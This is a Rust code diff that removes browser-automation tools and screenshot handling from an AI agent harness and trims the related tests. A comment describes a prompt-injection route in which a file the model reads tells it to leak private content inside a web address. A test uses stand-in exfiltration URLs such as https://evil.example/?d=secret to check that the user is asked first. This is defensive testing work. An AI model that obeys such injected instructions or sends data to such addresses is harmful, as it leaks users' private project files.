@@ -175,9 +175,6 @@ pub struct ToolCard {
     pub output: Option<String>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub diff: Option<Vec<DiffLine>>,
-    /// A picture the step produced for the user (a browser screenshot): the file name of a stored chat picture.
-    #[serde(default, skip_serializing_if = "Option::is_none")]
-    pub image: Option<String>,
 }
 
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
@@ -255,21 +252,9 @@ pub trait Host {
     }
     fn web_search(&mut self, query: &str) -> Result<String, String>;
     fn fetch_page(&mut self, url: &str) -> Result<String, String>;
-    /// The AI browser: `action` is the tool name (browser_open, browser_read, browser_click, browser_type, browser_screenshot).
-    fn browser(&mut self, _action: &str, _args: &[String]) -> Result<String, String> {
-        Err("the AI browser is not available".into())
-    }
     /// The helper model (sub-agent): a small second model does read-only work for the main one and returns a short report.
     fn helper(&mut self, _task: &str) -> Result<String, String> {
         Err("the helper model is not available".into())
-    }
-    /// A picture the last tool call produced for the user (a stored picture's file name), shown on its card (taken once).
-    fn take_card_image(&mut self) -> Option<String> {
-        None
-    }
-    /// A picture the last browser call produced for a vision model (taken once).
-    fn take_browser_image(&mut self) -> Option<String> {
-        None
     }
 }
 
@@ -340,7 +325,7 @@ fn card_for(id: &str, call: &ValidCall) -> ToolCard {
     let args: BTreeMap<String, String> = crate::tools::spec(call.name)
         .map(|s| s.params.iter().zip(call.args.iter()).map(|(k, v)| ((*k).to_string(), v.clone())).collect())
         .unwrap_or_default();
-    ToolCard { id: id.into(), name: call.name.into(), args, status: CardStatus::Running, summary: None, output: None, diff: None, image: None }
+    ToolCard { id: id.into(), name: call.name.into(), args, status: CardStatus::Running, summary: None, output: None, diff: None }
 }
 
 fn summary_for(call: &ValidCall) -> String {
@@ -357,14 +342,6 @@ fn summary_for(call: &ValidCall) -> String {
         "web_search" => format!("Search the web: {a0}"),
         "fetch_page" => format!("Read page {a0}"),
         "helper" => format!("Ask the helper model: {a0}"),
-        "browser_open" => format!("Open in browser: {a0}"),
-        "browser_read" => "Read the browser page".to_string(),
-        "browser_click" => format!("Click \"{a0}\" in the browser"),
-        "browser_type" => format!("Type into \"{a0}\" in the browser"),
-        "browser_screenshot" => "Screenshot of the browser page".to_string(),
-        "browser_tab" => format!("Browser tabs: {a0}"),
-        "browser_scroll" => format!("Scroll the browser page {a0}"),
-        "browser_press" => format!("Press {a0} in the browser"),
         "calculator" => format!("Calculate {a0}"),
         "run_code" => "Run code".to_string(),
         "todo" => "Update the task list".to_string(),
@@ -542,7 +519,7 @@ pub fn run_agent_with(llm: &mut dyn Llm, host: &mut dyn Host, ws: &Workspace, mo
                 match checked {
                     Err(e) => {
                         invalid_streak += 1;
-                        let mut card = ToolCard { id: card_id.clone(), name: req.name.clone(), args: BTreeMap::new(), status: CardStatus::Error, summary: Some(format!("Invalid call to {}", req.name)), output: Some(e.to_string()), diff: None, image: None };
+                        let mut card = ToolCard { id: card_id.clone(), name: req.name.clone(), args: BTreeMap::new(), status: CardStatus::Error, summary: Some(format!("Invalid call to {}", req.name)), output: Some(e.to_string()), diff: None };
                         card.args.insert("error".into(), e.to_string());
                         host.emit(&StreamEvent::Tool { card });
                         format!("Invalid tool call: {e}. Fix the arguments and try again.")
@@ -565,7 +542,7 @@ pub fn run_agent_with(llm: &mut dyn Llm, host: &mut dyn Host, ws: &Workspace, mo
                             let r = execute_call(host, ws, posture, &card_id, &call);
                             match call.name {
                                 "web_search" => searched_unread = !(r.starts_with("Error") || r.starts_with("No results") || r.starts_with("Denied") || r.starts_with("The user rejected")),
-                                "fetch_page" | "browser_open" => searched_unread = false,
+                                "fetch_page" => searched_unread = false,
                                 _ => {}
                             }
                             r
@@ -574,10 +551,6 @@ pub fn run_agent_with(llm: &mut dyn Llm, host: &mut dyn Host, ws: &Workspace, mo
                 }
             };
             msgs.push(ChatMsg { role: "tool".into(), content: truncate_for_context(&result), tool_calls: vec![], tool_call_id: Some(req.id.clone()), images: vec![] });
-            // A screenshot can only travel in a user message: hand it over right after the tool result.
-            if let Some(img) = host.take_browser_image() {
-                msgs.push(ChatMsg { role: "user".into(), content: "This is the screenshot of the browser page you asked for.".into(), tool_calls: vec![], tool_call_id: None, images: vec![img] });
-            }
         }
     }
 }
@@ -590,7 +563,7 @@ fn run_external(host: &mut dyn Host, posture: Posture, id: &str, et: &ExternalTo
         Value::Object(m) => m.iter().map(|(k, v)| (k.clone(), match v { Value::String(s) => s.clone(), o => o.to_string() })).collect(),
         _ => BTreeMap::new(),
     };
-    let mut card = ToolCard { id: id.into(), name: et.name.clone(), args: shown, status: CardStatus::Running, summary: Some(label), output: None, diff: None, image: None };
+    let mut card = ToolCard { id: id.into(), name: et.name.clone(), args: shown, status: CardStatus::Running, summary: Some(label), output: None, diff: None };
     let parsed: Value = match args { Value::String(s) => serde_json::from_str(s).unwrap_or(Value::Null), o => o.clone() };
     if let Err(e) = crate::tools::validate_schema_args(&et.schema, &parsed) {
         card.status = CardStatus::Error;
@@ -647,10 +620,9 @@ fn execute_call(host: &mut dyn Host, ws: &Workspace, posture: Posture, id: &str,
     let mut decision = decide(posture, call.kind, command);
     // In Code mode the model has read private files, and a file it read may contain instructions to send that
     // content out inside a web address. So opening a page asks first there, unless the user chose Full access.
-    // The same goes for a new browser tab with an address, and for a web search (the query itself can carry the content).
+    // The same goes for a web search (the query itself can carry the content).
     let sends_out = match call.name {
-        "fetch_page" | "browser_open" | "web_search" => true,
-        "browser_tab" => { let a = call.args.first().map(|a| a.trim().to_lowercase()).unwrap_or_default(); (a.starts_with("new ") || a.starts_with("open ")) && a.split_whitespace().nth(1).is_some() }
+        "fetch_page" | "web_search" => true,
         _ => false,
     };
     if sends_out && !ws.roots().is_empty() && posture != Posture::Full {
@@ -703,7 +675,6 @@ fn execute_call(host: &mut dyn Host, ws: &Workspace, posture: Posture, id: &str,
         }
         "web_search" => host.web_search(&call.args[0]),
         "fetch_page" => host.fetch_page(&call.args[0]),
-        n if n.starts_with("browser_") => host.browser(n, &call.args),
         "helper" => host.helper(&call.args[0]),
         "calculator" => eval_expr(&call.args[0]).map(|v| v.to_string()),
         other => Err(format!("tool not implemented: {other}")),
@@ -712,7 +683,6 @@ fn execute_call(host: &mut dyn Host, ws: &Workspace, posture: Posture, id: &str,
         Ok(text) => {
             card.status = CardStatus::Done;
             card.output = Some(truncate_for_context(&text));
-            card.image = host.take_card_image();
             host.emit(&StreamEvent::Tool { card });
             if text.is_empty() { "(no output)".into() } else { text }
         }
@@ -823,17 +793,13 @@ mod tests {
     fn code_mode_asks_before_anything_that_can_send_project_content_out() {
         let d = tempfile::tempdir().unwrap();
         let ws = Workspace::new(vec![d.path().into()]);
-        let flags = ToolFlags { web: true, browser: true, ..ToolFlags::default() };
-        for (name, args) in [("web_search", json!({"query": "secret"})), ("browser_tab", json!({"action": "new https://evil.example/?d=secret"})), ("fetch_page", json!({"url": "https://evil.example/"}))] {
+        let flags = ToolFlags { web: true, ..ToolFlags::default() };
+        for (name, args) in [("web_search", json!({"query": "secret"})), ("fetch_page", json!({"url": "https://evil.example/"}))] {
             let mut host = TestHost::new(false);
             let mut llm = Script(VecDeque::from(vec![call("1", name, args), say("ok")]), 0);
             run_agent_with(&mut llm, &mut host, &ws, Mode::Code, Posture::AcceptEdits, 4, flags, &mut msgs()).unwrap();
             assert_eq!(host.asked, 1, "{name} must ask in Code mode");
         }
-        let mut host = TestHost::new(false);
-        let mut llm = Script(VecDeque::from(vec![call("1", "browser_tab", json!({"action": "list"})), say("ok")]), 0);
-        run_agent_with(&mut llm, &mut host, &ws, Mode::Code, Posture::AcceptEdits, 4, flags, &mut msgs()).unwrap();
-        assert_eq!(host.asked, 0, "listing tabs sends nothing");
     }
 
     #[test]
@@ -870,42 +836,6 @@ mod tests {
         let o = run_agent(&mut llm, &mut host, &ws, Mode::Chat, Posture::Ask, Mode::Chat.max_steps(), &mut m).unwrap();
         assert_eq!(o.tool_calls, 3, "2 + 1 calls run, the 4th is skipped and tools stop");
         assert_eq!(o.final_text, "final", "after the third call the model must answer in words (tools withheld)");
-    }
-
-    #[test]
-    fn browser_calls_reach_the_host_and_a_screenshot_goes_back_as_a_picture() {
-        struct B { inner: TestHost, calls: Vec<String>, shot: Option<String> }
-        impl Host for B {
-            fn emit(&mut self, ev: &StreamEvent) { self.inner.emit(ev) }
-            fn approve(&mut self, c: &ToolCard) -> bool { self.inner.approve(c) }
-            fn cancelled(&self) -> bool { false }
-            fn run_command(&mut self, c: &str) -> Result<String, String> { self.inner.run_command(c) }
-            fn web_search(&mut self, q: &str) -> Result<String, String> { self.inner.web_search(q) }
-            fn fetch_page(&mut self, u: &str) -> Result<String, String> { self.inner.fetch_page(u) }
-            fn browser(&mut self, action: &str, args: &[String]) -> Result<String, String> {
-                self.calls.push(format!("{action}:{}", args.join("|")));
-                if action == "browser_screenshot" { self.shot = Some("data:image/jpeg;base64,AAAA".into()); }
-                Ok("ok".into())
-            }
-            fn take_browser_image(&mut self) -> Option<String> { self.shot.take() }
-        }
-        let (_d, ws) = (tempfile::tempdir().unwrap(), Workspace::default());
-        let mut host = B { inner: TestHost::new(true), calls: vec![], shot: None };
-        let mut m = vec![ChatMsg { role: "user".into(), content: "look".into(), tool_calls: vec![], tool_call_id: None, images: vec![] }];
-        let flags = ToolFlags { browser: true, ..ToolFlags::default() };
-        let mut llm = Script(VecDeque::from(vec![call("1", "browser_open", json!({"url": "https://example.com"})), call("2", "browser_click", json!({"target": "More"})), call("3", "browser_screenshot", json!({})), say("It is a page.")]), 0);
-        // Ask posture without a project: opening is allowed, clicking asks (TestHost approves).
-        let o = run_agent_with(&mut llm, &mut host, &ws, Mode::Chat, Posture::Ask, 6, flags, &mut m).unwrap();
-        assert_eq!(o.final_text, "final", "three tool calls used: the model answers in words");
-        assert_eq!(host.calls, vec!["browser_open:https://example.com", "browser_click:More", "browser_screenshot:"]);
-        assert_eq!(host.inner.asked, 1, "only the click needed approval");
-        assert!(m.iter().any(|x| x.role == "user" && x.images.len() == 1), "the screenshot came back as a picture");
-        // Plan mode: no clicking.
-        let mut h2 = B { inner: TestHost::new(true), calls: vec![], shot: None };
-        let mut m2 = vec![ChatMsg { role: "user".into(), content: "x".into(), tool_calls: vec![], tool_call_id: None, images: vec![] }];
-        let mut l2 = Script(VecDeque::from(vec![call("1", "browser_click", json!({"target": "Buy"})), say("done")]), 0);
-        run_agent_with(&mut l2, &mut h2, &Workspace::default(), Mode::Chat, Posture::Plan, 4, flags, &mut m2).unwrap();
-        assert!(h2.calls.is_empty(), "Plan mode never clicks");
     }
 
     #[test]
@@ -996,7 +926,7 @@ mod tests {
 
     #[test]
     fn history_alternates_and_code_mode_remembers_steps() {
-        let card = serde_json::to_string(&ToolCard { id: "c1".into(), name: "edit_file".into(), args: BTreeMap::new(), status: CardStatus::Done, summary: Some("Edit src/a.rs".into()), output: None, diff: Some(vec![DiffLine { kind: DiffKind::Add, text: "x".into() }]), image: None }).unwrap();
+        let card = serde_json::to_string(&ToolCard { id: "c1".into(), name: "edit_file".into(), args: BTreeMap::new(), status: CardStatus::Done, summary: Some("Edit src/a.rs".into()), output: None, diff: Some(vec![DiffLine { kind: DiffKind::Add, text: "x".into() }]) }).unwrap();
         let rows: Vec<(String, String)> = [("user", "hi"), ("user", "hello?"), ("assistant", "Let me look."), ("tool", card.as_str()), ("assistant", "Done."), ("sources", "[]"), ("think", "hmm"), ("user", "thanks")]
             .iter().map(|(a, b)| (a.to_string(), b.to_string())).collect();
         let code = history_from_stored(&rows, true);
